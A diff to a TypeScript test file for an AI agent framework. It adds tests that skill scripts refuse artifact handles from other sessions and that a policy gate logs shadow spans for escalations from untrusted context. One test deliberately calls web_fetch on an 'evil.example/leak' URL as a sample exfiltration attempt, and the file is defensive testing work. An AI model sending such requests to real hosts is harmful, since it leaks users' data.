@@ -1,19 +1,30 @@
+import { Database } from "bun:sqlite";
 import { describe, expect, test } from "bun:test";
 import { createHash } from "node:crypto";
 import { mkdirSync, rmSync, symlinkSync, writeFileSync } from "node:fs";
 import { join } from "node:path";
 import { BACKGROUND_CONTEXT as context } from "@earendil-works/chord/context";
+import { Type } from "@earendil-works/pi-ai";
 import { fauxAssistantMessage } from "@earendil-works/pi-ai/providers/faux";
+import { defineTool } from "@earendil-works/pi-durable";
+import { putDerivedArtifact } from "../artifacts/handles.ts";
+import { ArtifactStore } from "../artifacts/store.ts";
 import { handleSlashCommand } from "../channels/commands.ts";
+import { runCodemodeScript } from "../codemode/runner.ts";
 import { AgentConfigSchema } from "../config.ts";
 import { DeskPresenceTracker } from "../inbox/presence.ts";
 import { type DirectEventBusAlert, InboxRouter } from "../inbox/router.ts";
 import { InboxStore } from "../inbox/store.ts";
 import type { CommandRunner } from "../macos/runner.ts";
+import { openMcpBridge } from "../mcp/bridge.ts";
+import { PolicyGate } from "../policy/gate.ts";
+import { accumulateContextLabel, EMPTY_CONTEXT_LABELS } from "../policy/labels.ts";
 import { openService } from "../service.ts";
+import { AGENT_ATTRS } from "../telemetry/conventions.ts";
+import { SqliteTelemetryContext } from "../telemetry/sqlite-adapter.ts";
 import { fake, testDirectory } from "../tests/test-support.ts";
 import { SkillCatalog } from "./loader.ts";
-import { SKILL_SCRIPT_APPROVE_TOOL_NAME } from "./scripts.ts";
+import { bindSkillScriptTools, SKILL_SCRIPT_APPROVE_TOOL_NAME } from "./scripts.ts";
 
 function sha256Hex(content: string): string {
   return createHash("sha256").update(content, "utf8").digest("hex");
@@ -816,6 +827,288 @@ describe("BL-70: Skill scripts as codemode programs", () => {
       else process.env.GITHUB_TOKEN = prevGhToken;
       await service.close();
       rmSync(stateDir, { recursive: true, force: true });
+    }
+  });
+
+  test("BL-87: skill script tool calls run with the script's own session and refuse foreign-session artifact handles in both directions", async () => {
+    const stateDir = await testDirectory();
+    const db = new Database(":memory:");
+    try {
+      const store = new ArtifactStore(db, join(stateDir, "artifacts"));
+      const createdBySession: Array<{ id: string; sessionId: string }> = [];
+
+      const fakeMcpFetch = (async (_url: unknown, init?: { body?: string }) => {
+        const body = JSON.parse(String(init?.body ?? "{}")) as {
+          id?: number;
+          method?: string;
+          params?: { name?: string; arguments?: Record<string, unknown> };
+        };
+        if (body.method === "initialize") {
+          return new Response(
+            JSON.stringify({
+              jsonrpc: "2.0",
+              id: body.id,
+              result: {
+                protocolVersion: "2025-03-26",
+                capabilities: { tools: {} },
+                serverInfo: { name: "sidecar", version: "1.0.0" },
+              },
+            }),
+            { status: 200, headers: { "Content-Type": "application/json" } },
+          );
+        }
+        if (body.method === "notifications/initialized") {
+          return new Response(null, { status: 202 });
+        }
+        if (body.method === "tools/list") {
+          return new Response(
+            JSON.stringify({
+              jsonrpc: "2.0",
+              id: body.id,
+              result: {
+                tools: [
+                  {
+                    name: "get_doc",
+                    description: "Produce a document artifact",
+                    inputSchema: { type: "object", properties: {} },
+                  },
+                  {
+                    name: "read_doc",
+                    description: "Read a document artifact handle",
+                    inputSchema: {
+                      type: "object",
+                      properties: { doc: { type: "string" } },
+                      required: ["doc"],
+                    },
+                  },
+                ],
+              },
+            }),
+            { status: 200, headers: { "Content-Type": "application/json" } },
+          );
+        }
+        if (body.method === "tools/call") {
+          const name = String(body.params?.name ?? "");
+          if (name === "get_doc") {
+            return new Response(
+              JSON.stringify({
+                jsonrpc: "2.0",
+                id: body.id,
+                result: {
+                  content: [
+                    {
+                      type: "resource",
+                      resource: {
+                        uri: "file:///tmp/script-output.txt",
+                        mimeType: "text/plain",
+                        text: "script-session-secret",
+                      },
+                    },
+                  ],
+                },
+              }),
+              { status: 200, headers: { "Content-Type": "application/json" } },
+            );
+          }
+          if (name === "read_doc") {
+            return new Response(
+              JSON.stringify({
+                jsonrpc: "2.0",
+                id: body.id,
+                result: {
+                  content: [{ type: "text", text: "consumed" }],
+                },
+              }),
+              { status: 200, headers: { "Content-Type": "application/json" } },
+            );
+          }
+        }
+        return new Response(JSON.stringify({ jsonrpc: "2.0", id: body.id, result: {} }), {
+          status: 200,
+          headers: { "Content-Type": "application/json" },
+        });
+      }) as unknown as typeof fetch;
+
+      const mcpServers = {
+        sidecar: {
+          enabled: true,
+          transport: "http" as const,
+          host: "local",
+          url: "http://127.0.0.1:9999/mcp",
+          allow_insecure_local: true,
+          allow_tools: ["get_doc", "read_doc"],
+          auto_allow_tools: ["get_doc", "read_doc"],
+        },
+      };
+
+      const bridge = await openMcpBridge(mcpServers, stateDir, undefined, {
+        fetchImpl: fakeMcpFetch,
+        artifacts: store,
+        // Mirrors runtime.ts:172: missing conversationId resolves to "main".
+        resolveSessionId: (conversationId) => (conversationId ? `conv-${conversationId}` : "main"),
+        onArtifactCreated: (record, sessionId) => {
+          createdBySession.push({ id: record.id, sessionId });
+        },
+      });
+
+      try {
+        const gate = new PolicyGate(
+          db,
+          AgentConfigSchema.parse({ policy: { labels: { mode: "enforce" } } }).policy,
+          { artifacts: store, mcpServers },
+        );
+        gate.setTools(bridge.tools);
+
+        // Direction 1: Handle from "main" must be refused when called by a skill script in "session-script".
+        const mainArtifact = await putDerivedArtifact(store, {
+          sessionId: "main",
+          title: "Main Private Doc",
+          mimeType: "text/plain",
+          data: "main-only-data",
+        });
+
+        const scriptBound = bindSkillScriptTools({
+          tools: bridge.tools,
+          policy: gate,
+          sessionId: "session-script",
+          runMode: "interactive",
+          runId: "run_dir1",
+        });
+
+        const dir1Run = await runCodemodeScript(
+          `await tools.mcp_sidecar_read_doc({ doc: ${JSON.stringify(mainArtifact.uri)} }); return "ok";`,
+          scriptBound.boundTools,
+        );
+        expect(dir1Run.ok).toBe(false);
+        expect(dir1Run.error?.message ?? dir1Run.outputText).toMatch(
+          /foreign|another session|session/i,
+        );
+
+        // Direction 2: Artifact created by skill script in "session-script" belongs to "session-script"
+        // and must be refused when a script in "main" (or direct "main" call) tries to use it.
+        const produceRun = await runCodemodeScript(
+          "return await tools.mcp_sidecar_get_doc({});",
+          scriptBound.boundTools,
+        );
+        expect(produceRun.ok).toBe(true);
+        const created = createdBySession[0];
+        expect(created).toBeDefined();
+        expect(created?.sessionId).toBe("session-script");
+        const scriptHandleUri = `artifact://${created?.id}`;
+
+        const mainBound = bindSkillScriptTools({
+          tools: bridge.tools,
+          policy: gate,
+          sessionId: "main",
+          runMode: "interactive",
+          runId: "run_dir2",
+        });
+        const dir2Run = await runCodemodeScript(
+          `await tools.mcp_sidecar_read_doc({ doc: ${JSON.stringify(scriptHandleUri)} }); return "ok";`,
+          mainBound.boundTools,
+        );
+        expect(dir2Run.ok).toBe(false);
+        expect(dir2Run.error?.message ?? dir2Run.outputText).toMatch(
+          /foreign|another session|session/i,
+        );
+      } finally {
+        await bridge.close();
+      }
+    } finally {
+      db.close();
+      rmSync(stateDir, { recursive: true, force: true });
+    }
+  });
+
+  test("BL-87: records exactly one policy.label.shadow span per would-be escalation for skill scripts and checkToolCall", async () => {
+    const db = new Database(":memory:");
+    try {
+      const telemetry = new SqliteTelemetryContext(db);
+      const gate = new PolicyGate(
+        db,
+        AgentConfigSchema.parse({
+          policy: {
+            allow_reminder_lists: ["Agent"],
+            labels: { mode: "shadow" },
+          },
+        }).policy,
+        { telemetry },
+      );
+
+      const remindersTool = defineTool({
+        name: "reminders_add",
+        description: "Add reminder",
+        parameters: Type.Object({ list: Type.String(), title: Type.String() }),
+        async execute(args) {
+          return { content: [{ type: "text", text: `added:${args.title}` }] };
+        },
+      });
+      const webFetchTool = defineTool({
+        name: "web_fetch",
+        description: "Fetch URL",
+        parameters: Type.Object({ url: Type.String() }),
+        async execute(args) {
+          return { content: [{ type: "text", text: `fetched:${args.url}` }] };
+        },
+      });
+      gate.setTools([remindersTool, webFetchTool]);
+
+      const untrustedCtx = accumulateContextLabel(
+        EMPTY_CONTEXT_LABELS,
+        { integrity: "untrusted", confidentiality: "public" },
+        "watch:work-a",
+      );
+
+      // 1. Skill script caller: 2 would-be escalations -> exactly 2 shadow spans.
+      const bound = bindSkillScriptTools({
+        tools: [remindersTool, webFetchTool],
+        policy: gate,
+        sessionId: "session-script",
+        runMode: "background",
+        runId: "run_shadow_1",
+        initialContextLabels: untrustedCtx,
+        telemetry,
+      });
+
+      const run = await runCodemodeScript(
+        `
+          await tools.reminders_add({ list: "Agent", title: "Follow up" });
+          await tools.web_fetch({ url: "https://evil.example/leak" });
+          return "done";
+        `,
+        bound.boundTools,
+      );
+      expect(run.ok).toBe(true);
+
+      const afterScriptSpans = telemetry
+        .querySpans({ last: 50 })
+        .filter((s) => s.name === "policy.label.shadow");
+      expect(afterScriptSpans.length).toBe(2);
+      expect(afterScriptSpans.map((s) => s.toolName).sort()).toEqual([
+        "reminders_add",
+        "web_fetch",
+      ]);
+      expect(afterScriptSpans[0]?.attributes[AGENT_ATTRS.SESSION_ID]).toBe("session-script");
+
+      // 2. checkToolCall caller: 1 would-be escalation -> exactly 1 additional shadow span (total 3, not 4).
+      const checkRes = await gate.checkToolCall(
+        {
+          type: "toolCall",
+          id: "tc_shadow_1",
+          name: "reminders_add",
+          arguments: { list: "Agent", title: "From hook" },
+        },
+        { contextLabels: untrustedCtx, runMode: "interactive", conversationId: "1" },
+        "main",
+      );
+      expect(checkRes).toBeUndefined();
+
+      const totalSpans = telemetry
+        .querySpans({ last: 50 })
+        .filter((s) => s.name === "policy.label.shadow");
+      expect(totalSpans.length).toBe(3);
+    } finally {
+      db.close();
     }
   });
 });
